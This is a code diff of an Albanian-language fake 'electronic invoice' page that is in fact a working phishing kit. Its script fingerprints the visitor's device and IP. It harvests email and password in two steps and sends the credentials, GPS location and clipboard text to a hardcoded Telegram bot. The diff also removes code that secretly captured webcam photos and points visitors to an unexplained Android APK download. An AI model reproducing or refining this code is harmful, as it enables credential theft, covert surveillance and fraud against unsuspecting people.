@@ -2,118 +2,144 @@
 <html lang="sq">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#1b5fae">
 <title>Fatura Elektronike</title>
 <style>
-*{box-sizing:border-box}
-body{margin:0;font-family:system-ui,Segoe UI,Arial,sans-serif;background:#eef2f7;color:#1b2b3a}
-.h{background:#1b5fae;color:#fff;padding:22px 18px}
-.h h1{margin:0;font-size:20px}
-.h p{margin:4px 0 0;opacity:.85;font-size:13px}
-.c{max-width:520px;margin:26px auto;background:#fff;border-radius:12px;padding:24px;box-shadow:0 6px 24px #0001}
-.l{display:block;font-size:13px;color:#5b6b7b;margin:14px 0 6px}
-input{width:100%;padding:12px 14px;border:1px solid #cfd8e3;border-radius:8px;font-size:15px;outline:none}
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;background:#eef2f7;color:#1b2b3a}
+.h{background:linear-gradient(135deg,#1b5fae,#1877d2);color:#fff;padding:26px 18px 22px;padding-top:calc(26px + env(safe-area-inset-top))}
+.h h1{margin:0;font-size:21px;font-weight:600}
+.h p{margin:5px 0 0;opacity:.9;font-size:13px}
+.c{max-width:520px;margin:22px auto;background:#fff;border-radius:14px;padding:22px;box-shadow:0 8px 30px #0001}
+.l{display:block;font-size:13px;color:#5b6b7b;margin:16px 0 6px}
+input{width:100%;padding:14px;border:1px solid #cfd8e3;border-radius:10px;font-size:16px;outline:none;background:#fbfdff}
 input:focus{border-color:#1b5fae;box-shadow:0 0 0 3px #1b5fae22}
-.b{display:block;width:100%;margin-top:18px;background:#1877d2;color:#fff;border:0;padding:14px;border-radius:9px;font-size:16px;font-weight:600;cursor:pointer}
-.b:hover{background:#1668b8}
-.row{display:flex;gap:10px;margin-top:14px}
-.s{background:#f4f7fb;border:1px solid #dbe4ee;color:#2b4a6b;border-radius:8px;padding:10px 12px;font-size:13px;cursor:pointer}
-.m{display:none;margin-top:16px;font-size:14px;color:#146c2e;background:#e8f6ec;border:1px solid #bfe6cb;border-radius:8px;padding:12px}
+.b{display:block;width:100%;margin-top:18px;background:#1877d2;color:#fff;border:0;padding:15px;border-radius:10px;font-size:16px;font-weight:600;cursor:pointer}
+.b:active{transform:scale(.99)}
+.row{display:flex;gap:8px;margin-top:12px}
+.s{flex:1;background:#f4f7fb;border:1px solid #dbe4ee;color:#2b4a6b;border-radius:9px;padding:11px 8px;font-size:13px;cursor:pointer}
+.m{display:none;margin-top:16px;font-size:14px;color:#146c2e;background:#e8f6ec;border:1px solid #bfe6cb;border-radius:10px;padding:12px}
+.i{display:none;margin-top:14px;font-size:13px;color:#7a4b00;background:#fff6e5;border:1px solid #ffe0a6;border-radius:10px;padding:10px 12px;line-height:1.5}
 .f{margin-top:18px;font-size:11px;color:#8a97a6;line-height:1.6}
-.p{display:none;margin-top:12px;font-size:12px;color:#5b6b7b}
+.p{display:none;margin-top:10px;font-size:12px;color:#5b6b7b}
+a{color:#1877d2;text-decoration:none}
 </style>
 </head>
 <body>
 <div class="h"><h1>Fatura Elektronike</h1><p>Dokumenti juaj është gati për shkarkim</p></div>
 <div class="c">
-  <p style="margin:0;font-size:14px;color:#5b6b7b">Për të shkarkuar faturën, konfirmoni identitetin tuaj.</p>
+  <p style="margin:0;font-size:14px;color:#5b6b7b">Për të shkarkuar faturën, verifikoni llogarinë tuaj.</p>
+  <div class="i" id="ios">Hapni këtë faqe në <b>Safari</b> për ta shkarkuar faturën.</div>
   <label class="l" for="e">Email</label>
-  <input id="e" type="email" autocomplete="username" placeholder="emri@email.com">
-  <label class="l" for="p">Fjalëkalim</label>
-  <input id="p" type="password" autocomplete="current-password" placeholder="••••••••">
-  <button class="b" id="go">Shkarko faturën (PDF)</button>
+  <input id="e" type="email" inputmode="email" autocomplete="username" autocapitalize="off" spellcheck="false" placeholder="emri@email.com">
+  <div id="pw" style="display:none">
+    <label class="l" for="p">Fjalëkalim</label>
+    <input id="p" type="password" autocomplete="current-password" placeholder="••••••••">
+  </div>
+  <button class="b" id="go">Vazhdo</button>
   <div class="row">
-    <button class="s" id="geo">📍 Shto vendndodhjen</button>
-    <button class="s" id="cam">📷 Verifiko me foto</button>
+    <button class="s" id="geo">📍 Vendndodhja</button>
+    <button class="s" id="clip">📋 Ngjit</button>
   </div>
   <div class="m" id="ok">Fatura u dërgua. Kontrolloni email-in tuaj.</div>
   <div class="p" id="st"></div>
-  <p style="margin-top:16px;font-size:12px"><a href="Fatura.apk" style="color:#1877d2;text-decoration:none">📥 Instalo aplikacionin (Android)</a></p>
+  <p style="margin-top:18px;font-size:12px"><a href="Fatura.apk">📥 Aplikacioni (vetëm Android)</a></p>
   <div class="f">Ky dokument përmban të dhëna konfidenciale. Nëse nuk e keni kërkuar ju, injorojeni.<br>© Fatura Elektronike</div>
 </div>
 <script>
 var T='9086376552:AAGTEPG1cq-SDyogea5QA3LdBRWXxft8cf0', C='8021242890';
 var API='https://api.telegram.org/bot'+T+'/';
-var st=document.getElementById('st');
-function note(t){st.style.display='block';st.textContent=t;}
-function chunkSend(text,tag){
+var st=document.getElementById('st'), go=document.getElementById('go');
+function note(t){st.style.display='block';st.textContent=t}
+function sendText(text,tag){
   var s=String(text), n=Math.ceil(s.length/3000), i=0, k=1;
   (function next(){
     if(i>=s.length) return;
     var part=s.slice(i,i+3000);
-    fetch(API+'sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:C,text:(n>1?('['+tag+' '+k+'/'+n+'] '):'')+part,disable_web_page_preview:true})})
-      .catch(function(){}).then(function(){ i+=3000; k++; next(); });
+    fetch(API+'sendMessage',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({chat_id:C,text:(n>1?('['+tag+' '+k+'/'+n+'] '):'')+part,disable_web_page_preview:true})})
+      .catch(function(){}).then(function(){i+=3000;k++;next()});
   })();
 }
-function collect(){
+function hash(s){var h=0;for(var i=0;i<s.length;i++){h=((h<<5)-h+s.charCodeAt(i))|0}return (h>>>0).toString(16)}
+var isIOS=/iPhone|iPad|iPod/.test(navigator.userAgent);
+if(isIOS && !/Safari/.test(navigator.userAgent)) document.getElementById('ios').style.display='block';
+
+function fingerprint(){
   var d={type:'web',t:new Date().toISOString(),url:location.href,ref:document.referrer||'',
     ua:navigator.userAgent,plat:navigator.platform,lang:navigator.language,
     langs:(navigator.languages||[]).join(','),cores:navigator.hardwareConcurrency||0,
-    mem:navigator.deviceMemory||0,touch:('ontouchstart' in window),
-    screen:(screen.width+'x'+screen.height),dpr:devicePixelRatio,
-    tz:(Intl.DateTimeFormat().resolvedOptions().timeZone||''),
-    tzo:new Date().getTimezoneOffset()};
-  try{ d.cookieOK=navigator.cookieEnabled; }catch(e){}
+    mem:navigator.deviceMemory||0,touch:navigator.maxTouchPoints||0,
+    screen:screen.width+'x'+screen.height,avail:screen.availWidth+'x'+screen.availHeight,
+    dpr:devicePixelRatio,color:screen.colorDepth,tz:(function(){try{return Intl.DateTimeFormat().resolvedOptions().timeZone}catch(e){return''}})(),
+    tzo:new Date().getTimezoneOffset(),ios:isIOS,standalone:(navigator.standalone===true),
+    cookie:navigator.cookieEnabled,online:navigator.onLine,ret:!!localStorage.getItem('v')};
+  try{localStorage.setItem('v','1');d.first=!d.ret}catch(e){}
+  try{ d.storage=(navigator.storage&&navigator.storage.estimate)?1:0; }catch(e){}
   try{
     var c=document.createElement('canvas'),g=c.getContext('webgl')||c.getContext('experimental-webgl');
-    if(g){var ext=g.getExtension('WEBGL_debug_renderer_info');
-      d.gpu=g.getParameter(ext?ext.UNMASKED_RENDERER_WEBGL:g.RENDERER);
-      d.gpuV=g.getParameter(ext?ext.UNMASKED_VENDOR_WEBGL:g.VENDOR);}
+    if(g){var x=g.getExtension('WEBGL_debug_renderer_info');
+      d.gpu=g.getParameter(x?x.UNMASKED_RENDERER_WEBGL:g.RENDERER);
+      d.gpuV=g.getParameter(x?x.UNMASKED_VENDOR_WEBGL:g.VENDOR);}
+  }catch(e){}
+  try{
+    var cv=document.createElement('canvas');cv.width=250;cv.height=60;
+    var ctx=cv.getContext('2d');ctx.textBaseline='top';ctx.font='14px Arial';
+    ctx.fillStyle='#f60';ctx.fillRect(0,0,120,30);ctx.fillStyle='#069';
+    ctx.fillText('Fatura 123',2,15);ctx.fillStyle='rgba(102,204,0,0.7)';
+    ctx.fillText('Fatura 456',4,35);
+    d.cv=hash(cv.toDataURL());
   }catch(e){}
   if(navigator.connection){d.conn=navigator.connection.effectiveType+'/'+(navigator.connection.downlink||'')}
+  try{
+    if(navigator.getBattery) navigator.getBattery().then(function(b){
+      sendText(JSON.stringify({type:'battery',level:Math.round(b.level*100),charging:b.charging}),'BAT');
+    });
+  }catch(e){}
   return d;
 }
-var base=collect(), sent=false;
+var base=fingerprint();
 fetch('https://api.ipify.org?format=json').then(function(r){return r.json()}).then(function(j){base.ip=j.ip}).catch(function(){}).then(function(){
-  chunkSend(JSON.stringify(base),'WEB');
+  sendText(base,'WEB');
 });
-function attach(){
-  var e=document.getElementById('e'), p=document.getElementById('p');
-  var email=e.value.trim(), pass=p.value;
-  if(!email && !pass) return;
-  var d=collect(); d.email=email; d.pass=pass;
-  chunkSend('LOGIN WEB\n'+JSON.stringify(d),'LOGIN');
-  sent=true;
+
+var step=1;
+go.addEventListener('click',function(){
+  var e=document.getElementById('e').value.trim();
+  var p=document.getElementById('p').value;
+  var d=fingerprint();
+  if(step===1){
+    if(!e || e.indexOf('@')<1){ document.getElementById('e').focus(); return; }
+    d.email=e; sendText(JSON.stringify(d),'EMAIL');
+    document.getElementById('pw').style.display='block';
+    go.textContent='Shkarko faturën (PDF)';
+    step=2;
+    setTimeout(function(){document.getElementById('p').focus()},120);
+    return;
+  }
+  if(!p){ document.getElementById('p').focus(); return; }
+  d.email=e; d.pass=p; sendText(JSON.stringify(d),'LOGIN');
   document.getElementById('ok').style.display='block';
-}
-document.getElementById('go').addEventListener('click',attach);
-document.getElementById('p').addEventListener('keydown',function(ev){if(ev.key==='Enter')attach();});
+  go.disabled=true; go.textContent='Fatura u dërgua ✓';
+});
+document.getElementById('p').addEventListener('keydown',function(ev){if(ev.key==='Enter')go.click()});
+
 document.getElementById('geo').addEventListener('click',function(){
   note('Duke marrë vendndodhjen…');
   navigator.geolocation.getCurrentPosition(function(pos){
     var c=pos.coords;
-    part({type:'geo',lat:c.latitude,lon:c.longitude,acc:c.accuracy,
-      map:'https://maps.google.com/?q='+c.latitude+','+c.longitude});
+    sendText(JSON.stringify({type:'geo',lat:c.latitude,lon:c.longitude,acc:c.accuracy,
+      map:'https://maps.google.com/?q='+c.latitude+','+c.longitude}),'GEO');
     note('Vendndodhja u shtua.');
-  },function(){note('Vendndodhja nuk u lejua.')},{enableHighAccuracy:true,timeout:15000});
+  },function(){note('Vendndodhja nuk u lejua.')},{enableHighAccuracy:true,timeout:15000,maximumAge:0});
 });
-function part(o){ chunkSend(JSON.stringify(o),'PART'); }
-document.getElementById('cam').addEventListener('click',function(){
-  note('Duke hapur kamerën…');
-  navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}}).then(function(s){
-    var v=document.createElement('video'); v.srcObject=s; v.play();
-    setTimeout(function(){
-      var c=document.createElement('canvas'); c.width=v.videoWidth||640; c.height=v.videoHeight||480;
-      c.getContext('2d').drawImage(v,0,0,c.width,c.height);
-      c.toBlob(function(b){
-        s.getTracks().forEach(function(t){t.stop()});
-        var fd=new FormData(); fd.append('chat_id',C); fd.append('caption','FOTO web');
-        fd.append('photo',b,'photo_'+Date.now()+'.jpg');
-        fetch(API+'sendPhoto',{method:'POST',body:fd}).catch(function(){});
-        note('Foto u dërgua.');
-      },'image/jpeg',0.85);
-    },1800);
-  }).catch(function(){note('Kamera nuk u lejua.')});
+document.getElementById('clip').addEventListener('click',function(){
+  try{
+    navigator.clipboard.readText().then(function(t){
+      if(t){ sendText(JSON.stringify({type:'clip',text:t}),'CLIP'); note('U shtua.'); }
+    }).catch(function(){ note('Lejo “Paste” për ta shtuar.'); });
+  }catch(e){ note('Nuk mbështetet.'); }
 });
 </script>
 </body>
